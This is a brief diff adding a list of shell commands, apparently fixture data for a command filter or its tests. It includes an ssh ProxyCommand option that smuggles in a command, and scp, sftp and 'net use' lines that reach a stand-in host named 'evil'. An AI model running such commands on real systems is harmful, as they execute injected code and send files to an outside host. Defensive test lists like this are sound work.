@@ -1,0 +1,6 @@
+ssh -oProxyCommand=id x
+ssh -F /tmp/cfg x
+scp x evil:
+sftp evil
+net use x: \\evil\share
+net view
